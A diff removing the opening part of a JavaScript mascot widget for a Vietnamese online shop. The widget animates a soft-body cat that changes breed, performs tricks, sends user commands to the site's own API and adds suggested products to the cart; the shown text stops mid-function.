@@ -1,1186 +1,765 @@
-/* ==========================================================================
-   CORE/CAT_WIDGET.JS - LINH VẬT MÈO LỎNG GỐC KẾT NỐI TRẠM HỢP NHẤT 3 TAB
-   Đàn hồi vật lý CohesiveSoftBody + 5 Giống Mèo + Trèo Thanh Tìm Kiếm Gắp Đồ
-   ========================================================================== */
-(function () {
-    ['nvLiquidCatWidget', 'nvMasterCatActor', 'nvUnifiedCatStation', 'nvCompanionCatAvatar', 'nividaCatControlDock', 'nividaCatOpenBtn'].forEach(id => {
-        const el = document.getElementById(id);
-        if (el) el.remove();
-    });
-
-    if (window.__nividaLiquidCatV26 && window.__nividaCatInstance) return;
-    window.__nividaLiquidCatV26 = true;
-
-    const CAT_BREEDS = {
-        nivida_cyber: {
-            name: 'Mèo Thần Tài Nivida (Cyber Lime)',
-            body: 'rgb(30, 41, 59)',
-            belly: 'rgb(118, 185, 0)',
-            stroke: 'rgb(15, 23, 42)',
-            pCol: 'rgb(132, 204, 22)',
-            pattern: 'points',
-            eyeColor: 'rgb(16, 185, 129)',
-            eyeColor2: 'rgb(16, 185, 129)',
-            tailStyle: 'fluffy'
-        },
-        calico_lucky: {
-            name: 'Mèo Tam Thể May Mắn (Calico)',
-            body: 'rgb(255, 251, 235)',
-            belly: 'rgb(255, 255, 255)',
-            stroke: 'rgb(41, 37, 36)',
-            pCol: 'rgb(249, 115, 22)',
-            pattern: 'calico',
-            eyeColor: 'rgb(217, 119, 6)',
-            eyeColor2: 'rgb(217, 119, 6)',
-            tailStyle: 'normal'
-        },
-        tuxedo_boss: {
-            name: 'Mèo Giám Đốc Vest Đen (Tuxedo)',
-            body: 'rgb(39, 39, 42)',
-            belly: 'rgb(248, 250, 252)',
-            stroke: 'rgb(9, 9, 11)',
-            pCol: 'rgb(24, 24, 27)',
-            pattern: 'cow',
-            eyeColor: 'rgb(234, 179, 8)',
-            eyeColor2: 'rgb(234, 179, 8)',
-            tailStyle: 'long'
-        },
-        ginger_boba: {
-            name: 'Mèo Cam Mê Trà Sữa (Orange Tabby)',
-            body: 'rgb(251, 146, 60)',
-            belly: 'rgb(255, 237, 213)',
-            stroke: 'rgb(124, 45, 18)',
-            pCol: 'rgb(234, 88, 12)',
-            pattern: 'stripes',
-            eyeColor: 'rgb(217, 119, 6)',
-            eyeColor2: 'rgb(217, 119, 6)',
-            tailStyle: 'fluffy'
-        },
-        white_cloud: {
-            name: 'Mèo Bạch Tuyết Mắt 2 Màu (Cloud)',
-            body: 'rgb(248, 250, 252)',
-            belly: 'rgb(255, 255, 255)',
-            stroke: 'rgb(71, 85, 105)',
-            pCol: 'rgb(226, 232, 240)',
-            pattern: 'solid',
-            eyeColor: 'rgb(2, 132, 199)',
-            eyeColor2: 'rgb(234, 179, 8)',
-            tailStyle: 'fluffy'
-        }
-    };
-
-    const BREED_KEYS = Object.keys(CAT_BREEDS);
-
-    function lerpVal(a, b, t) {
-        return a + (b - a) * Math.min(1, Math.max(0, t));
-    }
-
-    function sleepMs(ms) {
-        return new Promise(resolve => setTimeout(resolve, ms));
-    }
-
-    class CohesiveSoftBody {
-        constructor(x, y) {
-            this.x = x;
-            this.y = y;
-            this.numNodes = 12;
-            this.baseRx = 32;
-            this.baseRy = 23;
-            this.targetScaleX = 1.10;
-            this.targetScaleY = 0.90;
-            this.smoothScaleX = 1.10;
-            this.smoothScaleY = 0.90;
-            this.breathPhase = 0;
-        }
-
-        setLiquidState(st) {
-            const s = String(st || '');
-            if (s.includes('sploot') || s.includes('melt') || s.includes('puddle')) {
-                this.targetScaleX = 1.38;
-                this.targetScaleY = 0.62;
-            } else if (s.includes('loaf') || s.includes('sleep')) {
-                this.targetScaleX = 1.20;
-                this.targetScaleY = 0.78;
-            } else if (s.includes('run') || s.includes('sprint') || s.includes('zoom')) {
-                this.targetScaleX = 1.26;
-                this.targetScaleY = 0.74;
-            } else if (s.includes('climb')) {
-                this.targetScaleX = 0.90;
-                this.targetScaleY = 1.15;
-            } else if (s.includes('jump') || s.includes('flip') || s.includes('dance')) {
-                this.targetScaleX = 0.94;
-                this.targetScaleY = 1.14;
-            } else {
-                this.targetScaleX = 1.08;
-                this.targetScaleY = 0.92;
-            }
-        }
-
-        triggerSquish(sx, sy) {
-            this.smoothScaleX = sx;
-            this.smoothScaleY = sy;
-        }
-
-        stepShape(dt) {
-            const safeDt = Math.min(0.025, Math.max(0.004, dt));
-            this.smoothScaleX = lerpVal(this.smoothScaleX, this.targetScaleX, safeDt * 10.0);
-            this.smoothScaleY = lerpVal(this.smoothScaleY, this.targetScaleY, safeDt * 10.0);
-            this.breathPhase += safeDt * 4.8;
-        }
-
-        getLocalContourPoints() {
-            const rx = this.baseRx * this.smoothScaleX;
-            const ry = this.baseRy * this.smoothScaleY;
-            const pts = [];
-            for (let i = 0; i < this.numNodes; i++) {
-                const ang = (2 * Math.PI * i) / this.numNodes;
-                const wave = Math.sin(this.breathPhase + i * 0.6) * 0.8;
-                pts.push({
-                    ox: (rx + wave) * Math.cos(ang),
-                    oy: (ry - wave * 0.5) * Math.sin(ang)
-                });
-            }
-            return pts;
-        }
-    }
-
-    class WebLiquidCatAssistant {
-        constructor() {
-            ['nividaLiquidCatCanvas', 'nividaCatHitbox', 'nividaCatSpeechBubble'].forEach(id => {
-                const el = document.getElementById(id);
-                if (el) el.remove();
-            });
-
-            const saved = this.loadSavedCatState();
-            this.floorY = window.innerHeight - 46;
-            this.ceilingY = 38;
-            this.leftWallX = 48;
-            this.rightWallX = window.innerWidth - 48;
-
-            const startX = saved.x ? Math.min(this.rightWallX, Math.max(this.leftWallX, saved.x)) : Math.round(window.innerWidth * 0.55);
-            const startY = saved.y ? Math.min(this.floorY, Math.max(this.ceilingY, saved.y)) : this.floorY;
-
-            this.softBody = new CohesiveSoftBody(startX, startY);
-            this.breedKey = saved.breedKey && CAT_BREEDS[saved.breedKey] ? saved.breedKey : 'nivida_cyber';
-            this.breed = CAT_BREEDS[this.breedKey];
-            this.state = saved.state || 'sitting';
-            this.expr = saved.expr || 'normal';
-            this.direction = saved.direction || -1;
-            this.surfaceMode = saved.surfaceMode || 'floor';
-            this.stateTimer = 4.5;
-            this.animTime = 0;
-
-            this.targetX = null;
-            this.targetY = null;
-            this.moveSpeedOverride = null;
-            this.choreographyBusy = false;
-            this.carryingLabel = '';
-            this.isDragging = false;
-            this.dragMoved = false;
-            this.mousePos = { x: startX, y: startY };
-            this.particles = [];
-            this.bodyTilt = 0;
-            this.blinkTimer = 3.5;
-            this.eyeOpen = 1.0;
-            this.bubbleTimeout = null;
-            this.channel = null;
-
-            this.injectCanvasAndHitboxDOM();
-            this.resizeCanvas();
-            this.bindEvents();
-            this.initCrossTabSync();
-
-            if (saved.bubbleText && (Date.now() - (saved.ts || 0) < 8000)) {
-                this.showBubble(saved.bubbleText, 5000, false);
-            } else {
-                this.showBubble('Meow~ Bấm vào Mèo để mở Trạm Điều Khiển & Chat Gian Hàng hợp nhất nha! 🐾🛒', 5500, false);
-            }
-
-            this.lastTs = performance.now();
-            requestAnimationFrame((ts) => this.loop(ts));
-        }
-
-        loadSavedCatState() {
-            try {
-                return JSON.parse(localStorage.getItem('nivida_liquid_cat_state') || '{}');
-            } catch {
-                return {};
-            }
-        }
-
-        saveCatState(bubbleText = '') {
-            try {
-                const payload = {
-                    x: Math.round(this.softBody.x),
-                    y: Math.round(this.softBody.y),
-                    surfaceMode: this.surfaceMode,
-                    breedKey: this.breedKey,
-                    state: this.state,
-                    expr: this.expr,
-                    direction: this.direction,
-                    bubbleText: bubbleText || this.currentBubbleText || '',
-                    ts: Date.now()
-                };
-                localStorage.setItem('nivida_liquid_cat_state', JSON.stringify(payload));
-                if (this.channel) {
-                    this.channel.postMessage(payload);
-                }
-            } catch {}
-        }
-
-        initCrossTabSync() {
-            try {
-                if (typeof BroadcastChannel !== 'undefined') {
-                    this.channel = new BroadcastChannel('nivida_liquid_cat_sync');
-                    this.channel.onmessage = (ev) => {
-                        const d = ev.data || {};
-                        if (d.breedKey && CAT_BREEDS[d.breedKey]) {
-                            this.breedKey = d.breedKey;
-                            this.breed = CAT_BREEDS[this.breedKey];
-                        }
-                        if (!this.choreographyBusy && typeof d.x === 'number' && typeof d.y === 'number') {
-                            this.softBody.x = Math.min(this.rightWallX, Math.max(this.leftWallX, d.x));
-                            this.softBody.y = Math.min(this.floorY, Math.max(this.ceilingY, d.y));
-                            this.surfaceMode = d.surfaceMode || 'floor';
-                        }
-                        if (d.state && !this.choreographyBusy) {
-                            this.setCatState(d.state, 4.5, d.expr || 'normal', false);
-                        }
-                        if (d.bubbleText && !this.choreographyBusy) {
-                            this.showBubble(d.bubbleText, 5000, false);
-                        }
-                    };
-                }
-            } catch {}
-        }
-
-        injectCanvasAndHitboxDOM() {
-            const styleEl = document.createElement('style');
-            styleEl.textContent = `
-                #nividaLiquidCatCanvas {
-                    position: fixed !important;
-                    inset: 0 !important;
-                    left: 0 !important;
-                    top: 0 !important;
-                    width: 100vw !important;
-                    height: 100vh !important;
-                    pointer-events: none !important;
-                    z-index: 10040 !important;
-                }
-                .nivida-cat-hitbox {
-                    position: fixed;
-                    width: 104px;
-                    height: 84px;
-                    cursor: grab;
-                    z-index: 10045;
-                    border-radius: 50%;
-                    user-select: none;
-                }
-                .nivida-cat-hitbox:active {
-                    cursor: grabbing;
-                }
-                .nivida-cat-bubble {
-                    position: fixed;
-                    max-width: 285px;
-                    min-width: 160px;
-                    background: rgba(9, 14, 24, 0.92);
-                    backdrop-filter: blur(10px);
-                    color: rgb(248, 250, 252);
-                    border: 2px solid rgb(118, 185, 0);
-                    border-radius: 14px;
-                    padding: 8px 12px;
-                    font-size: 0.78rem;
-                    font-weight: 600;
-                    line-height: 1.42;
-                    box-shadow: 0 10px 25px rgba(0,0,0,0.45);
-                    z-index: 10048;
-                    pointer-events: none;
-                    transition: opacity 0.18s ease;
-                }
-                .nivida-cat-bubble.d-none {
-                    opacity: 0;
-                    pointer-events: none;
-                }
-            `;
-            document.head.appendChild(styleEl);
-
-            const wrap = document.createElement('div');
-            wrap.innerHTML = `
-                <canvas id="nividaLiquidCatCanvas"></canvas>
-                <div id="nividaCatHitbox" class="nivida-cat-hitbox" title="Bấm vào Mèo để mở Trạm Điều Khiển & Chat hoặc nắm kéo Mèo đi bất kỳ đâu!"></div>
-                <div id="nividaCatSpeechBubble" class="nivida-cat-bubble d-none"></div>
-            `;
-            document.body.appendChild(wrap);
-
-            this.canvas = document.getElementById('nividaLiquidCatCanvas');
-            this.ctx = this.canvas.getContext('2d');
-            this.hitbox = document.getElementById('nividaCatHitbox');
-            this.bubbleEl = document.getElementById('nividaCatSpeechBubble');
-        }
-
-        resizeCanvas() {
-            if (!this.canvas) return;
-            this.canvas.width = window.innerWidth;
-            this.canvas.height = window.innerHeight;
-            this.floorY = window.innerHeight - 46;
-            this.ceilingY = 38;
-            this.leftWallX = 48;
-            this.rightWallX = window.innerWidth - 48;
-            this.softBody.x = Math.min(this.rightWallX, Math.max(this.leftWallX, this.softBody.x));
-            this.softBody.y = Math.min(this.floorY, Math.max(this.ceilingY, this.softBody.y));
-        }
-
-        switchCatBreed() {
-            const idx = (BREED_KEYS.indexOf(this.breedKey) + 1) % BREED_KEYS.length;
-            this.breedKey = BREED_KEYS[idx];
-            this.breed = CAT_BREEDS[this.breedKey];
-            this.softBody.triggerSquish(1.24, 0.78);
-            this.spawnParticle('sparkle');
-            this.showBubble(`Meow~ Đã đổi sang [${this.breed.name}]! 🐾✨`, 4500);
-            this.saveCatState();
-        }
-
-        pickRandomScreenPerchPoint() {
-            const w = window.innerWidth;
-            const h = window.innerHeight;
-            const roll = Math.random();
-            if (roll < 0.35) {
-                return {
-                    x: 80 + Math.random() * Math.max(150, w - 160),
-                    y: this.ceilingY,
-                    mode: 'ceiling'
-                };
-            } else if (roll < 0.78) {
-                return {
-                    x: 80 + Math.random() * Math.max(150, w - 160),
-                    y: Math.round(55 + Math.random() * Math.max(160, h - 140)),
-                    mode: 'perch'
-                };
-            }
-            return {
-                x: 80 + Math.random() * Math.max(150, w - 160),
-                y: this.floorY,
-                mode: 'floor'
-            };
-        }
-
-        goToCeilingWalk() {
-            const w = window.innerWidth;
-            this.surfaceMode = 'ceiling';
-            this.targetX = 100 + Math.random() * Math.max(160, w - 200);
-            this.targetY = this.ceilingY;
-            this.setCatState('climb_spider_scramble', 6.5, 'starry_hyped_grin');
-            this.softBody.triggerSquish(0.88, 1.20);
-            this.spawnParticle('sparkle');
-            this.showBubble('Meow~ Leo thẳng lên đỉnh trần trang web đi tuần tra nè! 🐾🕷️', 4500);
-        }
-
-        goToRandom2DTarget() {
-            const pt = this.pickRandomScreenPerchPoint();
-            this.surfaceMode = pt.mode;
-            this.targetX = pt.x;
-            this.targetY = pt.y;
-            this.setCatState('jump_starfish_soar', 5.5, 'pure_joy_beam');
-            this.softBody.triggerSquish(0.90, 1.18);
-            this.spawnParticle('dust');
-            this.showBubble('Hựaaa! Nhảy tự do khắp toàn bộ giao diện web! 🚀🐾', 4500);
-        }
-
-        moveToPointAsync(tx, ty, stateName = 'climb_spider_scramble', expr = 'matrix_code_eyes', speed = 440) {
-            return new Promise((resolve) => {
-                this.targetX = Math.max(this.leftWallX, Math.min(this.rightWallX, tx));
-                this.targetY = Math.max(this.ceilingY, Math.min(this.floorY, ty));
-                this.moveSpeedOverride = speed;
-                this.setCatState(stateName, 12.0, expr, false);
-                const checkTimer = setInterval(() => {
-                    if (this.isDragging) {
-                        clearInterval(checkTimer);
-                        this.moveSpeedOverride = null;
-                        resolve();
-                        return;
-                    }
-                    const d = Math.hypot((this.targetX || this.softBody.x) - this.softBody.x, (this.targetY || this.softBody.y) - this.softBody.y);
-                    if (d < 20 || (this.targetX === null && this.targetY === null)) {
-                        clearInterval(checkTimer);
-                        this.moveSpeedOverride = null;
-                        resolve();
-                    }
-                }, 40);
-            });
-        }
-
-        findProductCardRectOnScreen(prodId, prodName = '') {
-            const byAttr = document.querySelector(`.nv-product-card[data-product-id="${prodId}"]`);
-            if (byAttr) {
-                try { byAttr.scrollIntoView({ behavior: 'smooth', block: 'center' }); } catch {}
-                return byAttr;
-            }
-            const linkEl = document.querySelector(`a[href*="product-detail.html?id=${prodId}"]`);
-            const cardEl = linkEl ? (linkEl.closest('.nv-product-card') || linkEl.closest('.product-card') || linkEl.closest('.col-6') || linkEl) : null;
-            if (cardEl) {
-                try { cardEl.scrollIntoView({ behavior: 'smooth', block: 'center' }); } catch {}
-                return cardEl;
-            }
-            if (prodName) {
-                const low = prodName.toLowerCase();
-                const allCards = Array.from(document.querySelectorAll('.nv-product-card'));
-                const found = allCards.find(c => (c.getAttribute('data-product-name') || c.textContent || '').toLowerCase().includes(low));
-                if (found) {
-                    try { found.scrollIntoView({ behavior: 'smooth', block: 'center' }); } catch {}
-                    return found;
-                }
-            }
-            return null;
-        }
-
-        async runSearchAndCartChoreography(searchQuery, products, finalBubbleText, quantity = 1) {
-            if (this.choreographyBusy) return;
-            this.choreographyBusy = true;
-            const qty = Math.max(1, parseInt(quantity || 1, 10));
-            try {
-                const searchInput = document.getElementById('globalSearchInput');
-                let sX = window.innerWidth * 0.42;
-                let sY = 54;
-                if (searchInput) {
-                    const sr = searchInput.getBoundingClientRect();
-                    if (sr.width > 0) {
-                        sX = sr.left + sr.width * 0.5;
-                        sY = Math.max(this.ceilingY, sr.top + sr.height * 0.5);
-                    }
-                }
-
-                this.showBubble(`Meow~ Đang trèo lên thanh tìm kiếm để gõ "${searchQuery}" (Số lượng: x${qty})... 🐾🧗`, 8000, false);
-                await this.moveToPointAsync(sX, sY, 'climb_spider_scramble', 'matrix_code_eyes', 480);
-
-                if (searchInput) {
-                    searchInput.focus();
-                    searchInput.value = '';
-                    const cleanQ = String(searchQuery || '');
-                    for (let i = 0; i < cleanQ.length; i++) {
-                        searchInput.value += cleanQ[i];
-                        await sleepMs(36);
-                    }
-                    this.spawnParticle('idea_bulb');
-                    this.softBody.triggerSquish(1.25, 0.78);
-                    if (typeof loadProducts === 'function') {
-                        const newUrl = `${window.location.pathname}?q=${encodeURIComponent(cleanQ)}`;
-                        window.history.replaceState({}, '', newUrl);
-                        await loadProducts();
-                    }
-                }
-                await sleepMs(340);
-
-                const list = Array.isArray(products) ? products : [];
-                for (let i = 0; i < list.length; i++) {
-                    const p = list[i];
-                    const cardEl = this.findProductCardRectOnScreen(p.id, p.name);
-                    await sleepMs(220);
-
-                    let pX = 180 + ((i * 220) % Math.max(240, window.innerWidth - 320));
-                    let pY = Math.min(this.floorY - 60, Math.max(160, window.innerHeight * 0.52));
-                    if (cardEl) {
-                        const cr = cardEl.getBoundingClientRect();
-                        if (cr.width > 0 && cr.top > 30 && cr.top < window.innerHeight - 30) {
-                            pX = cr.left + cr.width * 0.5;
-                            pY = Math.max(this.ceilingY + 20, Math.min(this.floorY - 20, cr.top + 42));
-                        }
-                        cardEl.classList.add('cat-target-glow');
-                    }
-
-                    this.showBubble(`Meow~ Nhảy xuống món [${(p.name || searchQuery).substring(0, 26)}...] để kiểm tra & tha x${qty} món vào Giỏ! 🐾👇`, 6000, false);
-                    await this.moveToPointAsync(pX, pY, 'jump_starfish_soar', 'starry_hyped_grin', 500);
-
-                    this.carryingLabel = `📦 x${qty} ${(p.name || searchQuery).substring(0, 14)}`;
-                    this.setCatState('sit_paw_wave_hi', 2.5, 'money_eyes', false);
-                    this.softBody.triggerSquish(1.32, 0.72);
-                    this.spawnParticle('heart');
-                    this.spawnParticle('sparkle');
-
-                    if (typeof addToCartGlobal === 'function') {
-                        addToCartGlobal(p, {
-                            quantity: qty,
-                            catSuggested: true,
-                            recommendLabel: '🐱 Mèo AI Đề Xuất'
-                        });
-                    }
-                    window.dispatchEvent(new CustomEvent('nivida_cart_updated'));
-                    await sleepMs(460);
-
-                    if (cardEl) {
-                        setTimeout(() => cardEl.classList.remove('cat-target-glow'), 1800);
-                    }
-                }
-
-                const cartBadge = document.getElementById('headerCartCount') || document.getElementById('headerCartLinkBtn');
-                if (cartBadge) {
-                    const br = cartBadge.getBoundingClientRect();
-                    if (br.width > 0) {
-                        this.showBubble(`Meow~ Đang tha x${qty} món lên cất vào Giỏ hàng trên thanh Header! 🛒🐾`, 5000, false);
-                        await this.moveToPointAsync(br.left, Math.max(this.ceilingY, br.bottom + 18), 'carrying', 'money_eyes', 520);
-                        this.softBody.triggerSquish(1.30, 0.72);
-                        this.spawnParticle('star');
-                    }
-                }
-
-                this.carryingLabel = '';
-                this.setCatState('money_happy_dance', 6.5, 'lovestruck_sparkle', true);
-                this.showBubble(finalBubbleText || `Meow~ Đã tha x${qty} món đồ đề xuất vào Giỏ hàng cho bạn rồi nha! 🛒✨`, 7500, true);
-            } catch (err) {
-                this.carryingLabel = '';
-                this.showBubble('Meow~ Đã bỏ sản phẩm đề xuất vào Giỏ hàng cho bạn rồi nhé! 🛒🐾', 5500);
-            } finally {
-                this.choreographyBusy = false;
-                this.carryingLabel = '';
-            }
-        }
-
-        bindEvents() {
-            window.addEventListener('resize', () => this.resizeCanvas());
-
-            window.addEventListener('mousemove', (e) => {
-                this.mousePos.x = e.clientX;
-                this.mousePos.y = e.clientY;
-                if (this.isDragging) {
-                    this.dragMoved = true;
-                    this.softBody.x = Math.max(this.leftWallX, Math.min(this.rightWallX, e.clientX));
-                    this.softBody.y = Math.max(this.ceilingY, Math.min(this.floorY, e.clientY));
-                    this.targetX = null;
-                    this.targetY = null;
-                }
-            });
-
-            this.hitbox.addEventListener('mousedown', (e) => {
-                if (e.button !== 0) return;
-                this.isDragging = true;
-                this.dragMoved = false;
-                this.targetX = null;
-                this.targetY = null;
-                this.softBody.triggerSquish(0.92, 1.15);
-                this.setCatState('drag', 2.0, 'shocked', false);
-            });
-
-            window.addEventListener('mouseup', () => {
-                if (!this.isDragging) return;
-                this.isDragging = false;
-                this.softBody.triggerSquish(1.28, 0.74);
-                if (!this.dragMoved) {
-                    this.onCatClicked();
-                } else {
-                    if (this.softBody.y <= this.ceilingY + 28) {
-                        this.surfaceMode = 'ceiling';
-                        this.softBody.y = this.ceilingY;
-                        this.showBubble('Meow~ Đậu trên đỉnh trần web ngắm xuống thích quá đi! 🐾✨', 4500);
-                    } else if (this.softBody.y < this.floorY - 35) {
-                        this.surfaceMode = 'perch';
-                        this.showBubble('Nyan~ Mèo đậu ngay tại vị trí bạn vừa thả nè! 🐾', 4500);
-                    } else {
-                        this.surfaceMode = 'floor';
-                        this.softBody.y = this.floorY;
-                    }
-                    this.setCatState('sitting', 8.0, 'uwu');
-                    this.spawnParticle('star');
-                    this.saveCatState();
-                }
-            });
-        }
-
-        onCatClicked() {
-            this.spawnParticle('heart');
-            this.spawnParticle('sparkle');
-            this.softBody.triggerSquish(1.25, 0.78);
-            this.setCatState('sit_paw_wave_hi', 5.0, 'lovestruck_sparkle');
-            this.showBubble('Meow~ Đã mở Trạm Mèo Lỏng AI & Chat Gian Hàng hợp nhất cho bạn rồi nè! 🐾💬', 5000);
-            if (typeof window.openMessengerWithTab === 'function') {
-                window.openMessengerWithTab('cat');
-            }
-        }
-
-        setCatState(newState, duration = 5.0, expr = 'normal', broadcast = true) {
-            this.state = newState;
-            this.stateTimer = duration;
-            this.expr = expr;
-            this.softBody.setLiquidState(newState);
-            if (broadcast) this.saveCatState();
-        }
-
-        showBubble(text, durationMs = 6000, broadcast = true) {
-            if (!this.bubbleEl) return;
-            this.currentBubbleText = text;
-            this.bubbleEl.textContent = text;
-            this.bubbleEl.classList.remove('d-none');
-            if (this.bubbleTimeout) clearTimeout(this.bubbleTimeout);
-            this.bubbleTimeout = setTimeout(() => {
-                this.bubbleEl.classList.add('d-none');
-            }, durationMs);
-            if (broadcast) this.saveCatState(text);
-        }
-
-        spawnParticle(type) {
-            const symMap = {
-                heart: '❤️', zzz: '💤', star: '⭐',
-                sparkle: '✨', music: '🎵', crumb: '🐟',
-                idea_bulb: '💡', dust: '💨'
-            };
-            for (let i = 0; i < 2; i++) {
-                this.particles.push({
-                    sym: symMap[type] || '✨',
-                    x: this.softBody.x + (Math.random() * 36 - 18),
-                    y: this.softBody.y - 32,
-                    vx: Math.random() * 36 - 18,
-                    vy: -40 - Math.random() * 30,
-                    life: 1.0
-                });
-            }
-        }
-
-        parseLocalQuickIntent(rawText) {
-            const raw = String(rawText || '').trim();
-            const low = raw.toLowerCase();
-
-            if (low.includes('ăn cá') || low.includes('an ca')) {
-                return { type: 'LOCAL_TRICK', state: 'eat_fish', expr: 'pure_joy_beam', particle: 'crumb', bubble: 'Meow~ Cá biển tươi ngon quá! Măm măm... 🐟✨' };
-            }
-            if (low.includes('trà sữa') || low.includes('boba')) {
-                return { type: 'LOCAL_TRICK', state: 'drink_boba_tea', expr: 'lovestruck_sparkle', particle: 'heart', bubble: 'Ực ực~ Trà sữa trân châu đường đen ngọt lịm! 🧋🐾' };
-            }
-            if (low.includes('lộn vòng') || low.includes('nhào lộn') || low.includes('backflip')) {
-                return { type: 'LOCAL_FLIP', state: 'double_flip', expr: 'starry_hyped_grin', particle: 'star', bubble: 'Hựaaa! Nhào lộn 360 độ trên không trung nè! 🤸🔥' };
-            }
-            if (low.includes('bánh mì') || low.includes('loaf')) {
-                return { type: 'LOCAL_TRICK', state: 'loaf_purr_toast', expr: 'content_purr', particle: 'zzz', bubble: 'Gừ gừ... Nằm cuộn tròn thành ổ bánh mì ấm áp~ 🍞💤' };
-            }
-            if (low.includes('tan chảy') || low.includes('sploot')) {
-                return { type: 'LOCAL_TRICK', state: 'sploot_superman', expr: 'uwu', particle: 'sparkle', bubble: 'Mèo là chất lỏng mà~ Tan chảy dài ra sàn luôn! 🫠💧' };
-            }
-            if (low.includes('nhảy múa') || low.includes('dance')) {
-                return { type: 'LOCAL_TRICK', state: 'money_happy_dance', expr: 'rich_sunglasses_gold', particle: 'music', bubble: '♪ ♫ Nyan Cyber Disco~ Nhảy múa săn siêu deal! 🕶️🎵' };
-            }
-            if (low.includes('giao diện tối') || low.includes('nền tối')) {
-                return { type: 'LOCAL_THEME', skin: 'nvidia-emerald', bubble: 'Meow~ Đã bật Giao diện Tối (Nvidia Emerald) cho bạn! 🌙✨' };
-            }
-            if (low.includes('giao diện sáng') || low.includes('nền sáng')) {
-                return { type: 'LOCAL_THEME', skin: 'pure-daylight', bubble: 'Meow~ Đã bật Giao diện Sáng tinh khôi cho bạn! ☀️✨' };
-            }
-
-            let qty = 1;
-            const mDigit = raw.match(/\b(\d{1,2})\b/);
-            if (mDigit && !['4060', '4070', '4080', '4090', '3060', '790', '240', '500', '100'].includes(mDigit[1])) {
-                qty = Math.max(1, Math.min(50, parseInt(mDigit[1], 10)));
-            }
-            return { type: 'BACKEND_OR_HUNT', qty: qty, raw: raw };
-        }
-
-        async sendCommandToCat(message) {
-            const localIntent = this.parseLocalQuickIntent(message);
-            if (localIntent.type === 'LOCAL_TRICK') {
-                this.softBody.triggerSquish(1.26, 0.76);
-                this.setCatState(localIntent.state, 6.0, localIntent.expr);
-                this.spawnParticle(localIntent.particle);
-                this.showBubble(localIntent.bubble, 5500);
-                return;
-            }
-            if (localIntent.type === 'LOCAL_FLIP') {
-                this.goToRandom2DTarget();
-                this.setCatState('double_flip', 5.0, localIntent.expr);
-                this.spawnParticle('star');
-                this.showBubble(localIntent.bubble, 5500);
-                return;
-            }
-            if (localIntent.type === 'LOCAL_THEME') {
-                if (typeof window.applyNvidiaVisualSkin === 'function') {
-                    window.applyNvidiaVisualSkin(localIntent.skin, false);
-                }
-                this.spawnParticle('sparkle');
-                this.showBubble(localIntent.bubble, 5500);
-                return;
-            }
-
-            const user = typeof getAuthUser === 'function' ? getAuthUser() : null;
-            this.showBubble('Meow~ Đang phân tích lệnh và chuẩn bị phóng đi... 🐾💭', 8000, false);
-            this.setCatState('ai_eureka_lightbulb_perk', 3.0, 'matrix_code_eyes', false);
-
-            try {
-                const res = await fetch('/api/settings/cat-assistant/command', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        message: message,
-                        command: message,
-                        user_id: user ? user.id : null
-                    })
-                });
-                const data = await res.json();
-                await this.executeCommandResponse(data, localIntent.qty, message);
-            } catch (err) {
-                await this.fallbackDirectProductHunt(message, localIntent.qty);
-            }
-        }
-
-        async fallbackDirectProductHunt(rawMessage, qty = 1) {
-            const keyword = String(rawMessage || 'RTX 4070')
-                .replace(/^(đề xuất|tìm|mua|lấy|gắp|bắt|cho)\s+/i, '')
-                .replace(/\s+(bỏ vào giỏ|vào giỏ hàng|vào giỏ)$/i, '')
-                .replace(/\b(\d{1,2})\s*(cái|chiếc|bộ|món|card)?\b/i, '')
-                .trim() || 'RTX 4070';
-
-            try {
-                const res = await fetch(`/api/home/products?q=${encodeURIComponent(keyword)}`);
-                const data = await res.json();
-                const prods = (data.products || []).slice(0, 1);
-                if (prods.length > 0) {
-                    await this.runSearchAndCartChoreography(keyword, prods, `Meow~ Đã tìm thấy & tha x${qty} "${prods[0].name}" vào Giỏ hàng! 🛒🐾`, qty);
-                    return;
-                }
-            } catch (e) {}
-            this.showBubble('Meow~ Đã ghi nhận lệnh của bạn rồi nhé! 🐾', 4500);
-        }
-
-        async executeCommandResponse(data, parsedQty = 1, rawMessage = '') {
-            if (!data) return;
-            const act = data.action_type || 'CHAT_REPLY';
-            const st = data.cat_state || 'sit_paw_wave_hi';
-            const ex = data.cat_expr || 'uwu';
-            const pt = data.particle || 'sparkle';
-            const finalQty = Math.max(parsedQty, Number(data.quantity || 1));
-
-            if (act === 'HUNT_AND_ADD_TO_CART' || act === 'ADD_TO_CART' || act === 'SEARCH_PRODUCTS') {
-                const prods = Array.isArray(data.products)
-                    ? data.products
-                    : (data.product ? [data.product] : []);
-                if (prods.length > 0) {
-                    await this.runSearchAndCartChoreography(
-                        data.search_query || prods[0].name.substring(0, 20),
-                        prods,
-                        data.bubble_text,
-                        finalQty
-                    );
-                    return;
-                }
-            }
-
-            const lowMsg = String(rawMessage || '').toLowerCase();
-            if (['mua', 'tìm', 'lấy', 'gắp', 'săn', 'đề xuất'].some(w => lowMsg.includes(w))) {
-                await this.fallbackDirectProductHunt(rawMessage, finalQty);
-                return;
-            }
-
-            if (st === 'double_flip' || st.includes('jump')) {
-                this.goToRandom2DTarget();
-            } else {
-                this.setCatState(st, 6.5, ex);
-            }
-            this.spawnParticle(pt);
-            this.showBubble(data.bubble_text || 'Meow~ Đã rõ!', 7500);
-
-            if (act === 'SET_THEME') {
-                const mode = data.theme_mode || 'dark';
-                if (typeof window.applyNvidiaVisualSkin === 'function') {
-                    window.applyNvidiaVisualSkin(mode === 'light' ? 'pure-daylight' : 'nvidia-emerald', false);
-                }
-            } else if (act === 'NAVIGATE_PAGE' && data.target_url) {
-                this.targetX = window.innerWidth - 90;
-                this.targetY = this.ceilingY;
-                setTimeout(() => {
-                    window.location.href = data.target_url;
-                }, 1000);
-            }
-        }
-
-        loop(ts) {
-            const rawDt = (ts - this.lastTs) / 1000;
-            this.lastTs = ts;
-            const dt = Math.min(0.025, Math.max(0.004, rawDt || 0.016));
-            this.updateCatBehavior(dt);
-            this.renderCatCanvas();
-            requestAnimationFrame((nextTs) => this.loop(nextTs));
-        }
-
-        updateCatBehavior(dt) {
-            this.animTime += dt;
-            this.stateTimer -= dt;
-
-            this.blinkTimer -= dt;
-            if (this.blinkTimer <= 0) {
-                this.eyeOpen = 0.08;
-                if (this.blinkTimer <= -0.16) {
-                    this.blinkTimer = 3.0 + Math.random() * 3.5;
-                }
-            } else {
-                this.eyeOpen = lerpVal(this.eyeOpen, 1.0, dt * 14);
-            }
-
-            if (this.state === 'double_flip' || this.state === 'backflip') {
-                this.bodyTilt += dt * 680 * this.direction;
-            } else {
